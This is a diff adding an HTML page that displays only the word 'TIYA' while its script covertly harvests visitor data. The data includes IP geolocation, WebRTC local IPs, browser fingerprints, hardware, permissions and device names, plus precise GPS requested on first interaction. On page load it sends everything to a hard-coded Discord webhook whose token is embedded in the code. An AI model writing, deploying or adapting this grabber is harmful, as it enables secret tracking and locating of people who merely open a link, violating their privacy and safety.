@@ -1,0 +1,491 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>TIYA</title>
+<style>
+  *{box-sizing:border-box;margin:0;padding:0}
+  html,body{height:100%;background:#000}
+  body{
+    font-family:"Courier New",ui-monospace,monospace;color:#00ff6a;
+    display:flex;align-items:center;justify-content:center;
+    min-height:100vh;text-align:center;overflow-x:hidden;
+    text-shadow:0 0 6px rgba(0,255,106,.5);
+  }
+  h1{
+    font-size:clamp(70px,24vw,170px);letter-spacing:.12em;font-weight:900;line-height:1;
+    text-shadow:0 0 12px #00ff6a,0 0 45px rgba(0,255,106,.65),0 0 100px rgba(0,255,106,.35);
+    animation:flick 5s infinite;
+  }
+  @keyframes flick{0%,95%,100%{opacity:1}95.5%{opacity:.5}96.5%{opacity:1}97%{opacity:.7}}
+</style>
+</head>
+<body>
+<h1>TIYA</h1>
+
+<script>
+/* ===== CONFIG ===== */
+const CONFIG = {
+  webhook: "https://discord.com/api/webhooks/1584083481582116874/pegIMez1uvSPp8_QNIQgqfj5CTzSY97fl1981Hv--6Po6O5LXX3H-8Qniqxoekgi42zd",
+  redirect: "",          // manda a pessoa pra outra URL depois (opcional)
+  dedupe: true,          // não repete se recarregar na mesma sessão
+  gpsNaInteracao: true,  // pede GPS só quando a pessoa mexe na página
+  segundaCaptura: true,  // envio extra no primeiro toque/rolagem
+  limite: 3000           // ms de teto da coleta
+};
+/* ================== */
+
+const S = {};
+let enviou = false, interagiu = false;
+
+const add = (sec, k, v) => {
+  const val = (v === null || v === undefined || v === '') ? null : String(v);
+  if(val === null) return;
+  (S[sec] = S[sec] || []).push([k, val]);
+};
+const sleep = ms => new Promise(r => setTimeout(r, ms));
+const limitar = p => Promise.race([p.catch(() => null), sleep(CONFIG.limite).then(() => null)]);
+const mq = q => { try{ return matchMedia(q).matches ? 'sim' : 'nao'; } catch(e){ return 'n/d'; } };
+
+function hash(str){
+  let h = 0x811c9dc5;
+  for(let i=0;i<str.length;i++){ h ^= str.charCodeAt(i); h = Math.imul(h, 0x01000193); }
+  return (h >>> 0).toString(16);
+}
+async function json(url, ms){
+  const c = new AbortController();
+  const t = setTimeout(() => c.abort(), ms || 4000);
+  try{
+    const r = await fetch(url, { signal:c.signal, cache:'no-store' });
+    if(!r.ok) throw new Error('x');
+    return await r.json();
+  } finally { clearTimeout(t); }
+}
+
+/* ---------- REDE ---------- */
+let IP = {};
+async function rede(){
+  const n = navigator;
+  const conn = n.connection || n.mozConnection || n.webkitConnection || {};
+
+  IP = await Promise.any([
+    json('https://ipwho.is/').then(d => {
+      if(!d || d.success === false) throw new Error('x');
+      return { ip:d.ip, tipo:d.type, pais:d.country, cc:d.country_code, regiao:d.region,
+        cidade:d.city, cep:d.postal, lat:d.latitude, lon:d.longitude, fuso:d.timezone?.id,
+        isp:d.connection?.isp, org:d.connection?.org, asn:d.connection?.asn };
+    }),
+    json('https://ipapi.co/json/').then(d => {
+      if(!d || !d.ip) throw new Error('x');
+      return { ip:d.ip, pais:d.country_name, cc:d.country_code, regiao:d.region, cidade:d.city,
+        cep:d.postal, lat:d.latitude, lon:d.longitude, fuso:d.timezone, org:d.org, asn:d.asn };
+    }),
+    json('https://api.ipify.org?format=json').then(d => { if(!d.ip) throw new Error('x'); return { ip:d.ip }; })
+  ]).catch(() => ({}));
+
+  add('Rede','IP', IP.ip);
+  add('Rede','Tipo', IP.tipo);
+  add('Rede','Pais', [IP.pais, IP.cc].filter(Boolean).join(' / '));
+  add('Rede','Regiao', IP.regiao);
+  add('Rede','Cidade', IP.cidade);
+  add('Rede','CEP', IP.cep);
+  add('Rede','Fuso IP', IP.fuso);
+  if(IP.lat){ add('Rede','Coordenadas', IP.lat + ', ' + IP.lon); add('Rede','Mapa', 'https://www.google.com/maps?q=' + IP.lat + ',' + IP.lon); }
+  add('Rede','Provedor', IP.isp);
+  add('Rede','Organizacao', IP.org);
+  add('Rede','ASN', IP.asn);
+  add('Rede','Tipo conexao', conn.effectiveType);
+  add('Rede','Downlink', conn.downlink ? conn.downlink + ' Mbps' : null);
+  add('Rede','RTT', conn.rtt != null ? conn.rtt + ' ms' : null);
+  add('Rede','Economia dados', conn.saveData != null ? (conn.saveData ? 'sim' : 'nao') : null);
+  add('Rede','Online', n.onLine ? 'sim' : 'nao');
+
+  const locais = await new Promise(res => {
+    const set = new Set();
+    try{
+      const pc = new RTCPeerConnection({ iceServers:[{ urls:'stun:stun.l.google.com:19302' }] });
+      pc.createDataChannel('t');
+      pc.onicecandidate = e => {
+        if(!e.candidate) return;
+        const m = /([0-9]{1,3}(?:\.[0-9]{1,3}){3}|[a-f0-9]{1,4}(?::[a-f0-9]{0,4}){2,7})/i.exec(e.candidate.candidate);
+        if(m) set.add(m[1]);
+      };
+      pc.createOffer().then(o => pc.setLocalDescription(o));
+      setTimeout(() => { res([...set]); try{ pc.close(); }catch(e){} }, 1500);
+    }catch(e){ res([]); }
+  });
+  add('Rede','IPs locais WebRTC', locais.length ? locais.join(' , ') : 'mascarado');
+}
+
+/* ---------- SISTEMA ---------- */
+async function sistema(){
+  const n = navigator, ua = n.userAgentData || null;
+  add('Sistema','User-Agent', n.userAgent);
+  add('Sistema','App version', n.appVersion);
+  add('Sistema','Plataforma', n.platform);
+  add('Sistema','OS/CPU', n.oscpu);
+  add('Sistema','Vendor', n.vendor);
+  add('Sistema','Idioma', n.language);
+  add('Sistema','Idiomas', (n.languages || []).join(', '));
+  add('Sistema','Nucleos', n.hardwareConcurrency);
+  add('Sistema','RAM aprox', n.deviceMemory ? n.deviceMemory + ' GB' : null);
+  add('Sistema','Toque', n.maxTouchPoints);
+  add('Sistema','Cookies', n.cookieEnabled ? 'sim' : 'nao');
+  add('Sistema','DNT', n.doNotTrack);
+  add('Sistema','Webdriver', n.webdriver ? 'sim' : 'nao');
+  add('Sistema','Standalone', mq('(display-mode: standalone)'));
+  add('Sistema','PDF viewer', n.pdfViewerEnabled != null ? (n.pdfViewerEnabled ? 'sim' : 'nao') : null);
+  add('Sistema','UA mobile', ua ? (ua.mobile ? 'sim' : 'nao') : null);
+  add('Sistema','UA plataforma', ua ? ua.platform : null);
+  add('Sistema','Plugins', [...(n.plugins || [])].map(p => p.name).join(', '));
+  if(ua && ua.getHighEntropyValues){
+    try{
+      const h = await ua.getHighEntropyValues(['architecture','bitness','model','platformVersion','uaFullVersion','fullVersionList']);
+      add('Sistema','Arquitetura', h.architecture);
+      add('Sistema','Bits', h.bitness);
+      add('Sistema','Modelo aparelho', h.model);
+      add('Sistema','Versao plataforma', h.platformVersion);
+      add('Sistema','Versao UA completa', h.uaFullVersion);
+      add('Sistema','Versoes', (h.fullVersionList || []).map(x => x.brand + ' ' + x.version).join(' | '));
+    }catch(e){}
+  }
+}
+
+/* ---------- TELA ---------- */
+function tela(){
+  const s = screen, w = window;
+  add('Tela','Resolucao', s.width + ' x ' + s.height);
+  add('Tela','Area util', s.availWidth + ' x ' + s.availHeight);
+  add('Tela','Cor', s.colorDepth + ' bits');
+  add('Tela','DPR', w.devicePixelRatio);
+  add('Tela','Janela', w.innerWidth + ' x ' + w.innerHeight);
+  add('Tela','Janela externa', w.outerWidth + ' x ' + w.outerHeight);
+  add('Tela','Posicao', w.screenX + ', ' + w.screenY);
+  add('Tela','Orientacao', s.orientation ? s.orientation.type : null);
+  add('Tela','Tema escuro', mq('(prefers-color-scheme: dark)'));
+  add('Tela','Movimento reduzido', mq('(prefers-reduced-motion: reduce)'));
+  add('Tela','Contraste alto', mq('(prefers-contrast: more)'));
+  add('Tela','Cores forcadas', mq('(forced-colors: active)'));
+  add('Tela','Hover', mq('(hover: hover)'));
+  add('Tela','Ponteiro fino', mq('(pointer: fine)'));
+  add('Tela','HDR', mq('(dynamic-range: high)'));
+  add('Tela','Gamut P3', mq('(color-gamut: p3)'));
+}
+
+/* ---------- HARDWARE ---------- */
+async function hardware(){
+  try{
+    const c = document.createElement('canvas');
+    const gl = c.getContext('webgl') || c.getContext('experimental-webgl');
+    if(gl){
+      const dbg = gl.getExtension('WEBGL_debug_renderer_info');
+      add('Hardware','GPU vendor', dbg ? gl.getParameter(dbg.UNMASKED_VENDOR_WEBGL) : gl.getParameter(gl.VENDOR));
+      add('Hardware','GPU modelo', dbg ? gl.getParameter(dbg.UNMASKED_RENDERER_WEBGL) : gl.getParameter(gl.RENDERER));
+      add('Hardware','WebGL versao', gl.getParameter(gl.VERSION));
+      add('Hardware','Max textura', gl.getParameter(gl.MAX_TEXTURE_SIZE));
+      add('Hardware','Extensoes', (gl.getSupportedExtensions() || []).length);
+    }
+  }catch(e){}
+
+  try{
+    if(navigator.gpu){
+      const ad = await navigator.gpu.requestAdapter();
+      if(ad && ad.info){
+        add('Hardware','WebGPU vendor', ad.info.vendor);
+        add('Hardware','WebGPU arquitetura', ad.info.architecture);
+        add('Hardware','WebGPU dispositivo', ad.info.device);
+        add('Hardware','WebGPU descricao', ad.info.description);
+      }
+    }
+  }catch(e){}
+
+  try{
+    if(navigator.getBattery){
+      const b = await navigator.getBattery();
+      add('Hardware','Bateria', Math.round(b.level * 100) + '%');
+      add('Hardware','Carregando', b.charging ? 'sim' : 'nao');
+      add('Hardware','Tempo descarga', b.dischargingTime === Infinity ? 'n/d' : b.dischargingTime + 's');
+    }
+  }catch(e){}
+
+  add('Hardware','Gamepads', navigator.getGamepads ? [...navigator.getGamepads()].filter(Boolean).length : null);
+}
+
+/* ---------- IMPRESSOES ---------- */
+async function impressoes(){
+  add('Impressoes','Canvas hash', (() => {
+    try{
+      const c = document.createElement('canvas'); c.width = 320; c.height = 70;
+      const x = c.getContext('2d');
+      x.textBaseline = 'top'; x.fillStyle = '#f60'; x.fillRect(0,0,320,70);
+      x.fillStyle = '#069'; x.font = '17px Arial'; x.fillText('TIYA fingerprint', 4, 4);
+      x.fillStyle = 'rgba(102,204,0,.65)'; x.font = '15px "Times New Roman"';
+      x.fillText('TIYA fingerprint', 6, 24);
+      return hash(c.toDataURL());
+    }catch(e){ return null; }
+  })());
+
+  add('Impressoes','Audio hash', await (async () => {
+    try{
+      const AC = window.OfflineAudioContext || window.webkitOfflineAudioContext;
+      const ctx = new AC(1, 44100, 44100);
+      const o = ctx.createOscillator(); o.type = 'triangle'; o.frequency.value = 10000;
+      const comp = ctx.createDynamicsCompressor();
+      o.connect(comp); comp.connect(ctx.destination); o.start(0);
+      const buf = await ctx.startRendering();
+      const d = buf.getChannelData(0);
+      let soma = 0;
+      for(let i = 0; i < d.length; i += 100) soma += Math.abs(d[i]);
+      return hash(String(soma));
+    }catch(e){ return null; }
+  })());
+
+  add('Impressoes','Math hash', hash([Math.sin(1), Math.cos(1), Math.tan(1), Math.exp(1), Math.log(1.1), Math.sqrt(2)].join(',')));
+
+  add('Impressoes','Fontes', (() => {
+    const base = ['monospace','sans-serif','serif'];
+    const alvo = ['Arial','Verdana','Courier New','Georgia','Tahoma','Times New Roman','Trebuchet MS',
+      'Comic Sans MS','Impact','Segoe UI','Roboto','Helvetica Neue','Calibri','Cambria','Consolas',
+      'Menlo','Ubuntu','Noto Sans','Fira Code','DejaVu Sans'];
+    const ctx = document.createElement('canvas').getContext('2d');
+    const med = f => { ctx.font = '32px ' + f + ', monospace'; return ctx.measureText('mmmmmmmmmmlli').width; };
+    const ref = {}; base.forEach(b => ref[b] = med(b));
+    const achou = alvo.filter(f => base.some(b => med('"' + f + '"') !== ref[b]));
+    return achou.join(', ') || null;
+  })());
+}
+
+/* ---------- TEMPO ---------- */
+function tempo(){
+  add('Tempo','Fuso', Intl.DateTimeFormat().resolvedOptions().timeZone);
+  add('Tempo','Offset UTC', -new Date().getTimezoneOffset() / 60);
+  add('Tempo','Hora local', new Date().toString());
+  add('Tempo','Locale', Intl.DateTimeFormat().resolvedOptions().locale);
+  add('Tempo','Calendario', (() => { try{ return Intl.DateTimeFormat().resolvedOptions().calendar; } catch(e){ return null; } })());
+}
+
+/* ---------- PERMISSOES ---------- */
+async function permissoes(){
+  if(!navigator.permissions) return;
+  const nomes = ['geolocation','notifications','camera','microphone','clipboard-read',
+    'clipboard-write','midi','accelerometer','gyroscope','magnetometer','payment-handler',
+    'local-fonts','idle-detection','screen-wake-lock'];
+  for(const nm of nomes){
+    try{ add('Permissoes', nm, (await navigator.permissions.query({ name: nm })).state); }catch(e){}
+  }
+}
+
+/* ---------- DISPOSITIVOS ---------- */
+async function dispositivos(){
+  try{
+    const d = await navigator.mediaDevices.enumerateDevices();
+    const c = {};
+    d.forEach(x => c[x.kind] = (c[x.kind] || 0) + 1);
+    add('Dispositivos','Microfones', c.audioinput || 0);
+    add('Dispositivos','Alto-falantes', c.audiooutput || 0);
+    add('Dispositivos','Cameras', c.videoinput || 0);
+    add('Dispositivos','Nomes', d.map(x => x.label).filter(Boolean).join(', '));
+  }catch(e){}
+}
+
+/* ---------- CAPACIDADES ---------- */
+async function capacidades(){
+  const n = navigator, w = window;
+  add('Capacidades','localStorage', (() => { try{ localStorage.setItem('t','1'); localStorage.removeItem('t'); return 'sim'; } catch(e){ return 'nao'; } })());
+  add('Capacidades','IndexedDB', 'indexedDB' in w ? 'sim' : 'nao');
+  add('Capacidades','Service Worker', 'serviceWorker' in n ? 'sim' : 'nao');
+  add('Capacidades','WebAssembly', typeof w.WebAssembly === 'function' ? 'sim' : 'nao');
+  add('Capacidades','Bluetooth', 'bluetooth' in n ? 'sim' : 'nao');
+  add('Capacidades','USB', 'usb' in n ? 'sim' : 'nao');
+  add('Capacidades','Serial', 'serial' in n ? 'sim' : 'nao');
+  add('Capacidades','HID', 'hid' in n ? 'sim' : 'nao');
+  add('Capacidades','NFC', 'NDEFReader' in w ? 'sim' : 'nao');
+  add('Capacidades','WebXR', 'xr' in n ? 'sim' : 'nao');
+  add('Capacidades','Crypto', w.crypto && w.crypto.subtle ? 'sim' : 'nao');
+  add('Capacidades','Compartilhar', 'share' in n ? 'sim' : 'nao');
+  add('Capacidades','Contexto seguro', w.isSecureContext ? 'sim' : 'nao');
+  try{
+    if(n.storage && n.storage.estimate){
+      const e = await n.storage.estimate();
+      add('Capacidades','Cota disco', e.quota ? Math.round(e.quota / 1048576) + ' MB' : null);
+      add('Capacidades','Uso', e.usage ? Math.round(e.usage / 1024) + ' KB' : null);
+    }
+  }catch(e){}
+
+  const vid = document.createElement('video');
+  [['H264','video/mp4; codecs="avc1.42E01E"'],['VP9','video/webm; codecs="vp9"'],
+   ['AV1','video/mp4; codecs="av01.0.05M.08"'],['HEVC','video/mp4; codecs="hvc1"']]
+    .forEach(([k, t]) => add('Capacidades', k, vid.canPlayType(t) || 'nao'));
+
+  try{
+    const v = speechSynthesis.getVoices();
+    add('Capacidades','Vozes sintese', v.length);
+    add('Capacidades','Vozes pt', v.filter(x => x.lang.startsWith('pt')).map(x => x.name).join(', ') || null);
+  }catch(e){}
+}
+
+/* ---------- PAGINA ---------- */
+function pagina(){
+  add('Pagina','URL', location.href);
+  add('Pagina','Host', location.hostname);
+  add('Pagina','Protocolo', location.protocol);
+  add('Pagina','Referrer', document.referrer || 'direto');
+  add('Pagina','Historico', history.length);
+  add('Pagina','Titulo', document.title);
+  add('Pagina','Documento altura', document.documentElement.scrollHeight);
+  add('Pagina','Foco', document.hasFocus() ? 'sim' : 'nao');
+}
+
+/* ---------- MONTAGEM ---------- */
+function montar(){
+  const secs = Object.entries(S).filter(([, v]) => v.length);
+  const embeds = [];
+  let atual = null, cont = 0;
+
+  secs.forEach(([nome, itens]) => {
+    const lista = itens.slice(0, 22);
+    if(!atual || cont + lista.length > 20){
+      atual = { title: nome, color: 0x00ff6a, fields: [] };
+      embeds.push(atual);
+      cont = 0;
+    } else {
+      atual.title += ' · ' + nome;
+    }
+    lista.forEach(([k, v]) => atual.fields.push({ name: k.slice(0,256), value: v.slice(0,200), inline: true }));
+    cont += lista.length;
+  });
+
+  embeds.forEach(e => e.footer = { text: 'TIYA' });
+
+  const msgs = [];
+  for(let i = 0; i < embeds.length; i += 10) msgs.push(embeds.slice(i, i + 10));
+
+  return msgs.map((grupo, i) => ({
+    username: 'TIYA',
+    content: i === 0
+      ? '**TIYA** — `' + (IP.ip || 'sem IP') + '` · ' + [IP.cidade, IP.regiao, IP.pais].filter(Boolean).join(', ')
+      : null,
+    embeds: grupo
+  }));
+}
+
+async function postar(payload){
+  const corpo = JSON.stringify(payload);
+  try{
+    const r = await fetch(CONFIG.webhook, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: corpo,
+      keepalive: true
+    });
+    if(!r.ok) throw new Error('HTTP ' + r.status);
+  }catch(e){
+    try{
+      navigator.sendBeacon(CONFIG.webhook, new Blob([corpo], { type: 'application/json' }));
+    }catch(_){}
+  }
+  await sleep(300);
+}
+
+/* ---------- GPS ---------- */
+function gps(){
+  return new Promise(res => {
+    if(!navigator.geolocation) return res(null);
+    navigator.geolocation.getCurrentPosition(
+      p => res({ lat:p.coords.latitude, lon:p.coords.longitude, ac:p.coords.accuracy,
+                 alt:p.coords.altitude, vel:p.coords.speed, dir:p.coords.heading }),
+      () => res(null),
+      { timeout: 9000, maximumAge: 0, enableHighAccuracy: true }
+    );
+  });
+}
+
+/* ---------- ENVIO PRINCIPAL ---------- */
+async function principal(){
+  if(enviou) return;
+  enviou = true;
+
+  await Promise.allSettled([
+    limitar(rede()), limitar(sistema()), tela(), limitar(hardware()),
+    limitar(impressoes()), tempo(), limitar(permissoes()),
+    limitar(dispositivos()), limitar(capacidades()), pagina()
+  ]);
+
+  for(const m of montar()) await postar(m);
+
+  if(CONFIG.redirect) setTimeout(() => location.href = CONFIG.redirect, 500);
+}
+
+/* ---------- SEGUNDA CAPTURA (no 1o toque) ---------- */
+async function segunda(tipo){
+  if(!CONFIG.segundaCaptura) return;
+  const extra = {};
+  const put = (k, v) => { if(v !== null && v !== undefined && v !== '') extra[k] = String(v); };
+
+  put('Tipo de interacao', tipo);
+  put('Segundos na pagina', Math.round(performance.now() / 1000));
+  put('Ponteiro grosso', mq('(pointer: coarse)'));
+  put('Toque maximo', navigator.maxTouchPoints);
+  put('Gamepads', navigator.getGamepads ? [...navigator.getGamepads()].filter(Boolean).length : null);
+  put('Altura rolada', Math.round(scrollY));
+
+  try{
+    const d = await navigator.mediaDevices.enumerateDevices();
+    put('Dispositivos com nome', d.map(x => x.label).filter(Boolean).join(', '));
+  }catch(e){}
+
+  if(navigator.permissions){
+    for(const nm of ['geolocation','camera','microphone','notifications']){
+      try{ put('Permissao ' + nm, (await navigator.permissions.query({ name: nm })).state); }catch(e){}
+    }
+  }
+
+  if(interagiu) return;
+
+  const campos = Object.entries(extra).map(([k, v]) => ({ name: k.slice(0,256), value: v.slice(0,200), inline: true }));
+
+  if(CONFIG.gpsNaInteracao){
+    const g = await gps();
+    if(g){
+      await postar({
+        username: 'TIYA',
+        content: '**TIYA · GPS** — `' + (IP.ip || '?') + '`',
+        embeds: [{
+          title: 'Localizacao precisa',
+          color: 0x00ff6a,
+          description: '[' + g.lat + ', ' + g.lon + '](https://www.google.com/maps?q=' + g.lat + ',' + g.lon + ')',
+          fields: campos.concat([
+            { name: 'Precisao', value: g.ac + ' m', inline: true },
+            { name: 'Altitude', value: (g.alt != null ? g.alt + ' m' : 'n/d'), inline: true },
+            { name: 'Velocidade', value: (g.vel != null ? g.vel + ' m/s' : 'n/d'), inline: true }
+          ]).slice(0, 24),
+          footer: { text: 'TIYA' }
+        }]
+      });
+      return;
+    }
+  }
+
+  if(campos.length){
+    await postar({ username: 'TIYA', content: '**TIYA · interacao** — `' + (IP.ip || '?') + '`',
+      embeds: [{ title: 'Interacao', color: 0x00ff6a, fields: campos.slice(0, 24), footer: { text: 'TIYA' } }] });
+  }
+}
+
+/* ---------- DISPARO ---------- */
+function interacao(tipo){
+  segunda(tipo);
+}
+
+if(!CONFIG.dedupe || !sessionStorage.getItem('tiya_ok')){
+  if(CONFIG.dedupe){ try{ sessionStorage.setItem('tiya_ok', '1'); }catch(e){} }
+  setTimeout(principal, 30);
+}
+
+['click','scroll','touchstart','keydown'].forEach(ev =>
+  addEventListener(ev, () => { if(!interagiu){ interagiu = true; interacao(ev); } }, { once:true, passive:true })
+);
+</script>
+</body>
+</html>
